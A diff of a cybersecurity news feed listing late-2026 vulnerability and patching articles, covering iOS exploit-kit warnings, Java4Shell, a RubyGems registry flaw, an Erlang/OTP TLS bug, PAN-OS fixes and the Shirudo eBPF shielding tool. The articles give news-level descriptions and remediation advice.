-“New account registrations will also require an updated and secure iOS version.” concludes the advisory. “This is not a WhatsApp vulnerability – the malware exploits a vulnerability in older versions of the iPhone operating software, so it creates risk for any app on your device. We strongly encourage everyone to keep their apps and devices up to date, and take advantage of WhatsApp’s additional privacy and security features.”
-
-New account registrations will also require a secure iOS version. WhatsApp stresses that the problem lies in older versions of Apple’s operating system, not in its own app, so other apps on affected devices are also at risk.
-
-To protect your phone from malware, install the latest iOS update and avoid using jailbroken devices. If you suspect an infection, a factory reset may help, but it will erase all data, apps, photos and messages, so back up important files first. You can also contact Apple or your phone provider for help removing malware.
-
-WhatsApp recommends using only its official app and avoiding unofficial versions that could expose your messages, location and shared files. Remove apps downloaded from unknown sources, as they may contain malware. Be careful with links and files received through messages, especially from unknown senders. Check links before opening them and make sure you trust the sender before downloading or opening attachments. If you believe you are being targeted, follow WhatsApp’s account security recommendations.
-
-Telegram founder Pavel Durov raised the alarm over the weekend. He wrote on X that simply opening a website can be enough to compromise a mobile device. He warned that many iPhone users are being hacked and that their data is at risk even if their iOS version is only slightly outdated. According to other reports, Telegram now displays a warning on older iPhones asking users to update iOS to protect their devices.
-
-iPhone users are being hacked on a massive scale.If your iOS is even slightly outdated, all your data is at risk.Just opening a website can be enough to get you hacked.We're sending this warning to all our users on older iOS versions: pic.twitter.com/k2BKf5N5ua
-
-— Pavel Durov (@durov) November 27, 2026
-
-Their warnings follow Optimizely‘s recent fix for a flaw that allowed attackers to serve malware through major websites. Reports link the activity to two iOS exploit kits, Coruna and DarkSword, which target older iOS versions. Coruna reportedly affects iOS 13.0 to 17.2.1, while DarkSword targets versions 18.4 to 18.7.
-
-WhatsApp says these are its main concerns, but neither company has confirmed they caused the recent infections. Apple has patched the DarkSword flaws.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, newsletter)"
 798ff106d244,798ff106d244,2026-12-03 09:22 UTC,Vulnerabilities & Patching,,CIRCL KEV (exploited CVEs),Vulnerability Management,Article,[Previdian] GHSA-86W8-PWV3-4VPH - Confirmed Exploitation,https://vulnerability.circl.lu/vuln/GHSA-86W8-PWV3-4VPH,"A negative interval means the end event came first; when date-only inputs leave the order open, the result says so","Vulnerability timeline
 
 Sightings and recorded dates, grouped by day · UTC
@@ -2833,83 +2796,6 @@ For devices still waiting on the update, the notes list no workaround specific t
 The December release also adds opt-in features to Advanced Protection, including USB protection and an option that stops a phone from automatically rejoining unsecured Wi-Fi networks. They are separate from the 85 fixes.
 
 The separate monthly November bulletin fixed 216 flaws, among them CVE-2026-58868, a Critical-rated bug in Android 14 through 17 that could also allow remote code execution without user interaction."
-b6f92d47a9df,b6f92d47a9df,2026-12-02 15:04 UTC,Vulnerabilities & Patching,,Security Affairs,Vulnerability Management,Article,Java4Shell (CVE-2026-114938): what security teams need to check right now,https://securityaffairs.com/204548/security/java4shell-cve-2026-114938-what-security-teams-need-to-check-right-now.html,"Exploitation requires a specific combination of processor capabilities, a vulnerable Java runtime, and an application that passes attacker-controlled data to the affected decoder","Java4Shell exposes OpenJDK runtimes to remote code execution, putting applications like Jenkins and Confluence at risk.
-
-Security teams know which versions of Jenkins and Confluence they run. But do they know which Java runtime sits underneath?
-
-That question has become urgent following the November 17, 2026 disclosure of Java4Shell (CVE-2026-114938), a serious flaw in OpenJDK’s Base64 decoder. Security firm Calif demonstrated remote code execution against both applications.
-
-Oracle released patches the same day. The problem for security teams is finding vulnerable Java runtimes hidden inside applications and containers, then making sure those applications use the patched versions. Updating Java on a server achieves little if the affected application continues running an older, bundled JDK.
-
-What is Java4Shell, and how serious is it?
-
-The Common Vulnerabilities and Exposures (CVE) identifier CVE-2026-114938 covers a heap out-of-bounds write in OpenJDK’s hardware-accelerated Base64 decoder. Specially crafted input triggers memory corruption, potentially allowing attackers to read sensitive information, crash applications, or achieve unauthenticated remote code execution (RCE).
-
-In its technical disclosure, Calif assigned the vulnerability a score of 9.2 under the Common Vulnerability Scoring System (CVSS) 4.0. Oracle’s November security update rates the same flaw 8.1 under CVSS 3.1.
-
-Exploitation requires a specific combination of processor capabilities, a vulnerable Java runtime, and an application that passes attacker-controlled data to the affected decoder.
-
-Which Java installations and applications are affected?
-
-Calif traces the vulnerable code to OpenJDK 17.0.6. Unpatched builds across the Java 17, 21, 25, and 27 release lines are affected, alongside certain Oracle Java 8 Enterprise Performance Pack builds.
-
-The issue also affects distributions based on vulnerable OpenJDK code, including Amazon Corretto, Eclipse Temurin, Microsoft Build of OpenJDK, Azul Zulu, Red Hat OpenJDK, Oracle Java SE, and Oracle GraalVM.
-
-The decoding path in question needs an x86-64 processor that supports Advanced Vector Extensions 512 Vector Byte Manipulation Instructions (AVX-512 VBMI). ARM64 systems do not use this vulnerable optimization.
-
-Calif demonstrated unauthenticated RCE against default configurations of Keycloak, Atlassian Jira, Atlassian Confluence, JFrog Artifactory, Jenkins, and PingFederate. It also reported authenticated RCE in Apache Kafka Broker, Apache Solr, Elasticsearch, Gerrit, and Spinnaker.
-
-These findings do not mean every installation of those applications is exploitable. Each attack requires an application-specific path to the vulnerable code.
-
-Are attackers actively exploiting Java4Shell?
-
-Attack attempts have begun, although researchers have not established successful compromise in the monitoring results published so far.
-
-Researchers have detected attempts to exploit Java4Shell since November 18, although no successful compromises have been confirmed in the monitoring data published so far.
-
-On November 19, Previdian reported suspicious requests targeting its Jenkins honeypots, but researchers found no evidence of successful exploitation.
-
-GreyNoise’s monitoring also recorded Java4Shell attack attempts. As of November 20, its sensors had not confirmed any successful intrusions.
-
-Why does Java4Shell matter beyond another CVE?
-
-Java runtimes often sit within application bundles, container images, and vendor-maintained packages. A security team could know the exact version of Jenkins it runs yet still have no record of the Java installation that underpins it.
-
-Previous vulnerabilities, including the Oracle Identity Manager RCE flaw and earlier Confluence and Bamboo vulnerabilities, gave teams product-specific patch targets.
-
-Java4Shell complicates that work. An organization can run several Java distributions across servers and containers, including runtimes that application vendors bundle with their products.
-
-Finding those installations is an issue of exposure management. A conventional software inventory could identify the application but miss the vulnerable runtime underneath it.
-
-Which systems should security teams prioritize?
-
-Internet-facing services need immediate attention, especially those that accept requests without authentication. Keycloak, Jenkins, and Confluence are obvious places to start, given Calif’s findings.
-
-Check which Java version each application actually runs and whether the processor supports the vulnerable decoding path. Then establish whether an attacker can send input to that code.
-
-Don’t overlook applications that require users to log in. Calif demonstrated RCE through authenticated requests too, so restricting access to registered users doesn’t necessarily remove the risk.
-
-What should security teams do right now?
-
-Find every running Java runtime. Check servers, containers, application bundles, and appliances. Installed-package inventories alone will miss some embedded runtimes.
-
-Check the actual exposure. Establish the Java distribution and build, processor capabilities, network accessibility, and application input paths.
-
-Match patches to the correct vendor. Oracle released fixes on November 17, but downstream distributions maintain their own patched builds and release schedules. Confirm each vendor’s advisory before installing any updates.
-
-Make sure the update takes effect. Restart any affected processes, then confirm the versions of the Java executables used by each. Package updates do not mean that applications will stop using old bundled runtimes.
-
-Apply temporary mitigations where necessary. Calif recommends the -XX:-UseBASE64Intrinsics Java Virtual Machine setting to disable the vulnerable accelerated decoding path. Test the change and confirm that the application uses the intended settings.
-
-For further details on affected versions, patches, and vulnerability assessment, consult the Java4Shell FAQ.
-
-About the author: Kirsten Doyle has been in the technology journalism and editing space for nearly 24 years, during which time she has developed a great love for all aspects of technology, as well as words themselves. Her experience spans B2B tech, with a lot of focus on cybersecurity, cloud, enterprise, digital transformation, and data centre. Her specialties are in news, thought leadership, features, white papers, and PR writing, and she is an experienced editor for both print and online publications. She is also a regular writer at Bora.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Java4Shell)"
 3a3dc70033ba,3a3dc70033ba,2026-12-02 20:27 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management; Identity Security Posture Management,Article,HPE Patches Two 10.0-Rated Flaws That Could Allow Full Appliance Takeover and Data Access,https://thehackernews.com/2026/12/hpe-patches-two-100-rated-flaws-that.html,"Hewlett Packard Enterprise (HPE) has shipped security updates for two maximum-severity security flaws in Networking Central On-Premises (COP) that, if successfully exploited,...","Hewlett Packard Enterprise (HPE) has shipped security updates for two maximum-severity security flaws in Networking Central On-Premises (COP) that, if successfully exploited, could allow an attacker to seize control of affected devices and access sensitive information.
 
 The vulnerabilities are listed below -
@@ -7220,62 +7106,6 @@ Binding Operational Directive (BOD) 26-04: Prioritizing Security Updates Based o
 While BOD 26-04 applies only to FCEB agencies, CISA encourages all organizations to adopt risk-based vulnerability management and prioritize remediation of KEV Catalog vulnerabilities. CISA will continue to add vulnerabilities to the catalog that meet the specified criteria.
 
 Aware of an exploited vulnerability not currently listed in the KEV Catalog? Submit it for potential addition through CISA’s KEV Nomination Form. Potential KEV additions must have a CVE ID, evidence of exploitation, and clear mitigation guidance."
-f0da2d188aeb,f0da2d188aeb,2026-11-30 16:13 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management; Code Security,Article,Critical RubyGems Flaw Could Have Let Any Gem Publisher Run Code on the Registry,https://thehackernews.com/2026/11/critical-rubygems-flaw-could-have-let.html,"org, the central registry for the Ruby community's gems, has fixed a critical flaw that let any account with a push-capable API key feed an attacker-controlled regular...","RubyGems.org, the central registry for the Ruby community's gems, has fixed a critical flaw that let any account with a push-capable API key feed an attacker-controlled regular expression into the metadata of a gem upload.
-
-In local testing, the registry's maintainers chained the flaw with a memory corruption bug in Ruby's regexp compiler and reached remote code execution, they said in an advisory last week. Gem users do not need to do anything.
-
-A review of production telemetry and 29,100 gems published between October 5 and November 4 found ""no direct evidence of exploitation,"" the advisory says. Gaps remain: logs were not kept long enough, and upload payloads were not recorded, so earlier attempts cannot be ruled out.
-
-The flaw is tracked as GHSA-7h7w-m82c-x2xg and scores 9.0 on the CVSS scale, with no CVE assigned. It sat in how the registry reads the metadata a gem carries as YAML.
-
-The validator that screens that metadata ignored the !ruby/regexp YAML tag, so a field carrying the tag passed schema checks as plain text. Ruby's YAML library, Psych, then turned the field into a real regular expression, compiling whatever pattern the attacker supplied.
-
-All of this ran before the registry checked whether the account owned the gem name, so an attacker needed no gem of their own, only a push-capable API key.
-
-The test ran on Ruby 4.0.9, a version affected by the seven flaws in Ruby's regexp engine and string case conversion that the Ruby project patched on November 18. The advisory does not say which memory corruption bug the chain used.
-
-Even on a Ruby build that is not vulnerable to code execution, compiling an attacker's pattern can crash an upload worker or exhaust its memory.
-
-On the hosted service, schema validation now rejects regexp-tagged gemspec fields with an HTTP 422 error, according to the registry's security advisory. Gem metadata is also read with a restricted loader that refuses YAML aliases and allows only the handful of classes a valid gemspec uses. Patterns in OIDC access policies are capped at 255 characters before they are compiled, as an extra safeguard.
-
-The validation change entered the registry's public code repository on November 4 (UTC), three weeks before the disclosure; its commit history shows.
-
-What to do:
-
-Gem users: nothing. The hosted registry is fixed.
-
-Operators who self-host the RubyGems.org software: update to a commit containing the fix.
-
-Ruby applications have a separate job: the seven runtime flaws are fixed in Ruby 4.0.10, 3.4.13 and 3.3.14, listed in the Ruby project's security announcement.
-
-The registry hosts about 199,000 gems and has counted more than 278 billion downloads, its statistics page shows.
-
-The code execution in the maintainers' test came with the privileges of the gem-upload worker, in a local environment. The advisory does not say whether an attacker who got that far could have reached published gems or publishing credentials."
-219084f59099,219084f59099,2026-11-30 11:16 UTC,Vulnerabilities & Patching,,The Hacker News,Vulnerability Management; Identity Security Posture Management; Server & Workload Protection,Article,Critical Erlang/OTP TLS Flaw Could Let Attackers Impersonate Servers and Intercept Encrypted Traffic,https://thehackernews.com/2026/11/critical-erlangotp-tls-flaw-could-let.html,A critical security flaw has been disclosed in the Erlang/Open Telecom Platform (OTP) TLS client implementation that an attacker could exploit to impersonate a legitimate...,"A critical security flaw has been disclosed in the Erlang/Open Telecom Platform (OTP) TLS client implementation that an attacker could exploit to impersonate a legitimate HTTPS/TLS server and intercept encrypted communication.
-
-The vulnerability, tracked as CVE-2026-124286, carries a CVSS score of 9.1 out of 10.0.
-
-""An Erlang/OTP TLS client configured with full server authentication completes a TLS 1.2 handshake for example an ECDHE_RSA cipher suite when a malicious server sends no Certificate message and an unsigned ServerKeyExchange (that is, anonymous ECDH presented as an authenticated suite),"" the maintainers said in an advisory released last week.
-
-Security researcher Philip Calvin has been credited with discovering and reporting the flaw. It affects the following versions -
-
-OTP >= 17.0 (Fixed in 29.0.3, 28.5.0.9, 27.3.4.14)
-
-ssl >= 5.3.4 (Fixed in 11.7.3, 11.6.0.8, 11.2.12.10)
-
-Successful exploitation of CVE-2026-124286 can allow an attacker to trigger the flaw, bypass crucial authentication checks, and negotiate a TLS 1.2 handshake without sending a digital certificate to prove its identity. As a result, a client incorrectly accepts the connection as authenticated.
-
-An attacker in an adversary-in-the-middle (AitM) position could therefore impersonate a legitimate server to an affected client, and read and modify all traffic, even when the client is configured for full server authentication.
-
-The flaw impacts Erlang applications acting as TLS clients. As workarounds, it's recommended to use TLS-1.3 only. TLS 1.3 connections are not affected.
-
-""As a last resort, a client that must use TLS 1.2 and cannot yet take the fix can offer only static RSA key transport suites, which have no ServerKeyExchange and so are not subject to the unsigned-SKX bypass,"" Erlang said.
-
-However, this option is discouraged because static RSA does not provide forward secrecy and many servers no longer support these cipher suites, causing the TLS handshakes to fail. It's essential that users move to a patched release, or restrict the client to TLS 1.3.
-
-Over the last year, four critical-severity flaws in Erlang/OTP have been addressed, including CVE-2025-32433 (CVSS score: 10.0), CVE-2022-37026 (CVSS score: 9.8), CVE-2026-55953 (CVSS score: 9.1), and CVE-2026-89422 (CVSS score: 9.3).
-
-Following public disclosure of CVE-2025-32433, the vulnerability came under active exploitation in the wild in attacks targeting healthcare, agriculture, media and entertainment, and high technology sectors in the U.S., Canada, Brazil, India, and Australia to deliver reverse shells."
 31f67140c272,31f67140c272,2026-11-30 00:00 UTC,Vulnerabilities & Patching,,Anthropic Frontier Red Team,Vulnerability Management; Server & Workload Protection,Article,Finding and fixing an 18-year-old vulnerability in server firmware,https://www.anthropic.com/research/server-firmware-vulnerability,"Second, when it finally surfaced, our team and a team at Google discovered it independently at around the same time, which suggests that others with similar tools could have...","Alex Matrosov
 
 In early September, we used an unreleased, internal research model to analyze the networking code in EDK II, an open-source project that underpins most server firmware, and identified a security flaw, CVE-2026-97631. Our team reproduced the vulnerability on reference firmware in a controlled lab environment and confirmed code execution using a test harness. Alongside these findings, Claude developed a patch, which our team verified and shared with EDK II’s maintainers during the disclosure process. They merged a refined version into the EDK II reference code on October 15.
@@ -7509,6 +7339,33 @@ How does Socket prevent the delivery of security fixes from becoming another sup
 Feross also discusses why Socket makes its fixes for critical vulnerabilities freely available to the open source community and what it could take to remediate vulnerabilities in live production applications without redeploying them.
 
 Watch the full interview below."
+07c85991a3f6,a3d815e35bcf,2026-11-25 15:00 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Network Security; Vulnerability Management,Article,Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks,https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/,"Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October","Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
+
+The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
+
+Palo Alto rated the advisory informational and did not assign a CVSS score.
+
+Exploited Through PHP2Shell
+
+Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
+
+That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
+
+Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
+
+Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
+
+Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
+
+Who Needs to Patch Now
+
+Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
+
+Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
+
+The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
+
+That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service."
 adc82ae9b4ae,adc82ae9b4ae,2026-11-25 15:00 UTC,Vulnerabilities & Patching,LevelBlue,LevelBlue Blog,Vulnerability Management; Threat Intelligence; Attack Path Prediction,Article,Microsoft Perception (formerly Project Perception): When Exploits Move at Machine Speed,https://www.levelblue.com/blogs/levelblue-blog/microsoft-project-perception-when-exploits-move-at-machine-speed,[1] GTIG's later 2026 analysis found that zero-day exploitation had risen only marginally,"What Microsoft Perception Means for Security Teams
 
 The bottom line
@@ -7692,33 +7549,6 @@ References
 11. LevelBlue, ""LevelBlue Services for Microsoft Security"", accessed 5 November 2026.
 
 12. Microsoft Security Blog, ""Security for the agentic era, powered by Microsoft Perception"", 17 November 2026. 13. Microsoft, ""Microsoft Ignite 2026 Book of News"", 17 November 2026."
-07c85991a3f6,a3d815e35bcf,2026-11-25 15:00 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Network Security; Vulnerability Management,Article,Palo Alto Fixes Fragnesia Kernel Bug Chained With PHP2Shell in Firewall Attacks,https://www.infosecurity-magazine.com/news/palo-alto-fragnesia-php2shell-fix/,"Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October","Palo Alto Networks has released PAN-OS fixes for Fragnesia, a Linux kernel privilege escalation flaw that attackers chained with PHP2Shell to gain root access to firewalls.
-
-The vendor published advisory PAN-SA-2026-0015 on November 25, saying it had observed CVE-2026-46300 being exploited against internet-exposed PAN-OS management interfaces.
-
-Palo Alto rated the advisory informational and did not assign a CVSS score.
-
-Exploited Through PHP2Shell
-
-Fragnesia, first disclosed in May, is a kernel bug that lets an attacker with limited access raise their privileges to root. Palo Alto said the only known route to exploiting it on PAN-OS required attackers to first exploit PHP2Shell, the pair of critical PHP flaws disclosed in October.
-
-That first step needed an internet-facing management interface, or a dataplane interface carrying a management profile, the advisory said. Customers already running a PAN-OS build fixed for PHP2Shell were protected against this entry route.
-
-Dream reported in October that a suspected China-nexus actor had chained PHP2Shell and Fragnesia to root 24 Palo Alto firewalls and one internal firewall management server.
-
-Palo Alto's Unit 42 said on October 29 that it had verified the findings and that roughly 0.02% of the company's customer devices worldwide had management interfaces open to the internet and were affected.
-
-Read more on PHP2Shell: Chinese Actor Compromises US Government Network Via Chained PHP2Shell Exploit
-
-Who Needs to Patch Now
-
-Organizations whose management interface could be reached from the internet should install the fix right away and allow access only from trusted internal IP addresses, Palo Alto said. Where access was already limited that way, it said the risk was much lower but still recommended upgrading at the next maintenance window.
-
-Fixed builds covered PAN-OS 10.2, 11.1, 11.2, 12.1 and 12.2, and the advisory said all later releases were also fixed.
-
-The fixes followed Palo Alto's October advisory for CVE-2026-109618, one of the two PHP2Shell flaws, which rated it critical with a CVSS 4.0 score of 9.2 and reported attacks on management interfaces exposed online. It gave a lower score for setups that restricted access to a jump box, a dedicated machine used to administer other systems.
-
-That advisory said GlobalProtect portals, gateways and Clientless VPN were not affected. The exposure covered the management web interface, including its XML API service."
 0736e76b56e5,0736e76b56e5,2026-11-25 14:24 UTC,Vulnerabilities & Patching,,Malwarebytes Labs,AI Security; Vulnerability Management,Article,AI agents found an unpatched flaw after being told to “break in”,https://www.malwarebytes.com/blog/ai/2026/11/ai-agents-found-an-unpatched-flaw-after-being-told-to-break-in,"According to Amazon Threat Intelligence, that was enough to set an attack in motion that uncovered a previously unknown vulnerability and eventually gave the attacker full...",".kadence-column492657_678057-50 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column492657_678057-50 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column492657_678057-50 > .kt-inside-inner-col{flex-direction:column;}.kadence-column492657_678057-50 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column492657_678057-50 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column492657_678057-50 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column492657_678057-50{position:relative;}@media all and (max-width: 1024px){.kadence-column492657_678057-50 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column492657_678057-50 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
 
 In this article
@@ -10687,6 +10517,37 @@ Kris B, Incident Handler, Incident Management
 Ellen T, Lead Data Scientist, Vulnerability Management Team
 
 David Chismon, CTO for Architecture"
+9f081693029b,9f081693029b,2026-11-24 12:00 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Vulnerability Management; AI Security,Article,OpenAI and Cisco Release Open-Source Tool to Shield Unpatched Linux Systems,https://www.infosecurity-magazine.com/news/openai-cisco-shirudo-linux-shields/,"OpenAI and Cisco have released Shirudo, an open-source Linux security tool designed to temporarily block exploitation of known vulnerabilities until organizations can install...","OpenAI and Cisco have released Shirudo, an open-source Linux security tool designed to temporarily block exploitation of known vulnerabilities until organizations can install permanent patches.
+
+In a November 23 announcement, OpenAI said that Shirudo could guard live systems without forcing a restart.
+
+Greg Brockman, president and co-founder of OpenAI, commented, ""Finding a bug today doesn't mean you can patch every system tomorrow.""
+
+How the Shields Work
+
+Shirudo is built on extended Berkeley Packet Filter (eBPF), which allows vetted mini-programs run inside the Linux kernel, the core of the operating system.
+
+Each shield was designed to target only the one operation an exploit needed, leaving normal requests untouched, and operators could trial a proposed protection before approving it. OpenAI said shutting off a risky function entirely could cause an outage, because the same function could serve both attackers and legitimate users.
+
+Shields carried a cryptographic signature that was verified before it could load. A Trusted Platform Module (TPM), a hardware security chip, kept a log of every protection added or removed, giving teams evidence of what had been active on a system.
+
+Isovalent, a Cisco-owned company, described Shirudo as a rewrite of Tetragon, the open-source eBPF security platform it released in 2022. It said Tetragon already powered Live Protect, which Cisco uses to mitigate flaws in its own products.
+
+Read more on Linux flaws: Linux Flaws Exposed Before Fixes as Root Exploit Goes Public
+
+Java4Shell Test and Early Limits
+
+In a single controlled test, a shield written by OpenAI's Codex inserted validation into Java's Base64 decoding routine.
+
+Attached to an Elasticsearch instance that was already running, it stopped a Java4Shell exploit attempt while the application stayed online. Isovalent said the mitigation ""appears to be effective"" and would protect affected applications until OpenJDK was patched.
+
+The result came from a test designed and run by the project builders rather than an independent evaluation.
+
+Isovalent engineer John Fastabend said at a Linux kernel summit in 2026 that his team often came across vulnerabilities with no suitable point in the kernel where a shield could attach, LWN reported.
+
+Shirudo's GitHub repository described the project as pre-release, with production use requiring a Linux kernel carrying Shirudo's kernel patches and a TPM 2.0 chip.
+
+OpenAI said it hoped eventually to release shields that had already been tested at the same time flaws were disclosed. It added that the two companies were designing Shirudo so AI agents could investigate flaws, write shields and check that they worked and called automatically generated least-privilege policies a longer-term aim."
 63abbd084401,63abbd084401,2026-11-24 12:00 UTC,Vulnerabilities & Patching,,CISA Advisories,Vulnerability Management; Threat and Exposure Management,Article,CISA Adds Three Known Exploited Vulnerabilities to Catalog,https://www.cisa.gov/news-events/alerts/2026/11/24/cisa-adds-three-known-exploited-vulnerabilities-catalog,"While BOD 26-04 applies only to FCEB agencies, CISA encourages all organizations to adopt risk-based vulnerability management and prioritize remediation of KEV Catalog...","CISA has added three new vulnerabilities to its Known Exploited Vulnerabilities (KEV) Catalog, based on evidence of active exploitation.
 
 CVE-2026-131914 Idunno AntiCsrf Deserialization of Untrusted Data Vulnerability
@@ -11121,37 +10982,6 @@ Original Release
 2
 
 Initial CISA Republication of Schneider Electric CPCERT SEVD-2026-314-01 advisory"
-9f081693029b,9f081693029b,2026-11-24 12:00 UTC,Vulnerabilities & Patching,,Infosecurity Magazine,Vulnerability Management; AI Security,Article,OpenAI and Cisco Release Open-Source Tool to Shield Unpatched Linux Systems,https://www.infosecurity-magazine.com/news/openai-cisco-shirudo-linux-shields/,"OpenAI and Cisco have released Shirudo, an open-source Linux security tool designed to temporarily block exploitation of known vulnerabilities until organizations can install...","OpenAI and Cisco have released Shirudo, an open-source Linux security tool designed to temporarily block exploitation of known vulnerabilities until organizations can install permanent patches.
-
-In a November 23 announcement, OpenAI said that Shirudo could guard live systems without forcing a restart.
-
-Greg Brockman, president and co-founder of OpenAI, commented, ""Finding a bug today doesn't mean you can patch every system tomorrow.""
-
-How the Shields Work
-
-Shirudo is built on extended Berkeley Packet Filter (eBPF), which allows vetted mini-programs run inside the Linux kernel, the core of the operating system.
-
-Each shield was designed to target only the one operation an exploit needed, leaving normal requests untouched, and operators could trial a proposed protection before approving it. OpenAI said shutting off a risky function entirely could cause an outage, because the same function could serve both attackers and legitimate users.
-
-Shields carried a cryptographic signature that was verified before it could load. A Trusted Platform Module (TPM), a hardware security chip, kept a log of every protection added or removed, giving teams evidence of what had been active on a system.
-
-Isovalent, a Cisco-owned company, described Shirudo as a rewrite of Tetragon, the open-source eBPF security platform it released in 2022. It said Tetragon already powered Live Protect, which Cisco uses to mitigate flaws in its own products.
-
-Read more on Linux flaws: Linux Flaws Exposed Before Fixes as Root Exploit Goes Public
-
-Java4Shell Test and Early Limits
-
-In a single controlled test, a shield written by OpenAI's Codex inserted validation into Java's Base64 decoding routine.
-
-Attached to an Elasticsearch instance that was already running, it stopped a Java4Shell exploit attempt while the application stayed online. Isovalent said the mitigation ""appears to be effective"" and would protect affected applications until OpenJDK was patched.
-
-The result came from a test designed and run by the project builders rather than an independent evaluation.
-
-Isovalent engineer John Fastabend said at a Linux kernel summit in 2026 that his team often came across vulnerabilities with no suitable point in the kernel where a shield could attach, LWN reported.
-
-Shirudo's GitHub repository described the project as pre-release, with production use requiring a Linux kernel carrying Shirudo's kernel patches and a TPM 2.0 chip.
-
-OpenAI said it hoped eventually to release shields that had already been tested at the same time flaws were disclosed. It added that the two companies were designing Shirudo so AI agents could investigate flaws, write shields and check that they worked and called automatically generated least-privilege policies a longer-term aim."
 aa000b065230,f3cd79ca4ab0,2026-11-24 08:06 UTC,Vulnerabilities & Patching,,Cyble,Vulnerability Management; Server & Workload Protection; Identity Security Posture Management; Threat Intelligence,Article,Patching vCenter Zero-Day Is Only Step One,https://cyble.com/blog/cve-2026-123890-vcenter-zero-day-patching/,"20, 2026 ThreatDefence, VMware vCenter CVE-2026-123890 Zero-Day: Patching and Hunting The Cyber Sec Guru, How ARMORY CASTLE Used a vCenter Zero-Day to Reach ESXi Rescana, VMware...","CVE-2026-123890 is a critical authentication bypass in VMware vCenter's directory service, rated 9.8 out of 10. An attacker who can reach vCenter on the network can become administrator@vsphere.local without a password. A suspected China-nexus espionage group, ARMORY CASTLE, exploited it as a zero-day from early September 2026. Broadcom patched it on Nov. 19, and CISA gave U.S. federal agencies until Nov. 23 to fix it.
 
 Install the patch today. Then plan for the harder job. If anything that could reach your vCenter was compromised at any point since September, the patch closes the door but doesn't take back what went through it. In the intrusion researchers investigated, that included vCenter's SAML signing key, its master encryption key and Active Directory credentials copied straight out of virtual machine disks.
@@ -15378,7 +15208,7 @@ Benny Czarny: Maria, thank you so much for your time and for the opportunity to 
 
 Maria Varmazis: And that’s T-Minus Space-Cyber Briefing, brought to you by N2K Cyberwire. If you like what you heard today, you will also enjoy our newsletter, “Signals and Space.” You’ll get research and notes pulled together by our producer, Ethan Cook, and me, along with this week’s top space cyber news stories. Subscribe by visiting the Cyberwire.com/Newsletters. We’d love to know what you think of our podcast. Your feedback ensures we deliver the insights that keep you a step ahead in the rapidly-changing cybersecurity landscape. If you like the show, please share a rating and review in your podcast app. Please also fill out the survey in the show notes, or send an Email to Space@N2K.com. We are proud that N2K Cyberwire is part of the daily routine of the most influential leaders and operators in the public and private sector. From the Fortune 500 to many of the world’s preeminent intelligence and law enforcement agencies. N2K help’s cybersecurity professionals grow, learn and stay informed. As the nexus for discovery and connection, we bring you the people, the technology, and the ideas shaping the future of secure innovation. Learn how at N2k.com. Thank you for listening to T-Minus, I am your host, Maria Varmazis. This show is produced by Ethan Cook, and Liz Stokes. We’re mixed by Eliot Pelsman, and Trey Hester, with original music by Eliot Pelsman. Our Executive Producer is Jennifer Eiben, with content strategy by Ma’ayan Plaut. Peter Kilpe is our Publisher. See you next week."
 d6dd2958abbd,f3cd79ca4ab0,2026-11-20 21:03 UTC,Vulnerabilities & Patching,,Dark Reading,Server & Workload Protection; Vulnerability Management,Article,China's 'Armory Castle' Lays Siege to VMware vCenter Zero-Day,https://www.darkreading.com/cyberattacks-data-breaches/china-armory-castle-vmware-vcenter-zero-day,,
